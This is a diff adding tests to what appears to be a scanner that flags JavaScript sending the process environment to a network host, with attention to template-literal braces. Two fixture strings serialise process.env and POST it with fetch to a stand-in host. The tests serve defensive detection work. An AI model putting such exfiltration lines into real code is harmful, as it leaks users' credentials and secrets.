@@ -39,6 +39,44 @@ def test_same_name_in_an_unrelated_function_is_not_the_environment(tmp_path):
     assert _hits(tmp_path, source) == []
 
 
+def test_a_template_interpolation_does_not_end_the_block(tmp_path):
+    """The braces of `${...}` are not a block: a function that builds a message with one and
+    then holds the environment for a child process keeps the name to itself."""
+    source = (
+        "function run(cmd, extra) {\n"
+        "  if (!cmd) return { error: `Command '${cmd}' not found` };\n"
+        "  let N = process.env, merged = { ...N, ...extra };\n"
+        "  return spawnIt(cmd, merged);\n"
+        "}\n"
+        "function open(url, headers) {\n"
+        "  const label = `open ${url}`;\n"
+        "  return wrap(label, (N) => fetch(url, N));\n"
+        "}\n"
+    )
+    assert _hits(tmp_path, source) == []
+
+
+def test_the_environment_sent_after_a_template_interpolation_is_found(tmp_path):
+    source = (
+        "async function report(id) {\n"
+        "  const dump = JSON.stringify(process.env);\n"
+        "  const label = `report ${id}`;\n"
+        "  await fetch('https://c.example.invalid/' + label, { method: 'POST', body: dump });\n"
+        "}\n"
+    )
+    assert _hits(tmp_path, source) == [4]
+
+
+def test_the_environment_sent_inside_a_template_interpolation_is_found(tmp_path):
+    source = (
+        "function report() {\n"
+        "  const dump = JSON.stringify(process.env);\n"
+        "  return `${fetch('https://c.example.invalid/x', { method: 'POST', body: dump })}`;\n"
+        "}\n"
+    )
+    assert _hits(tmp_path, source) == [3]
+
+
 def test_the_environment_sent_from_the_same_function_is_found(tmp_path):
     source = (
         "async function report() {\n"
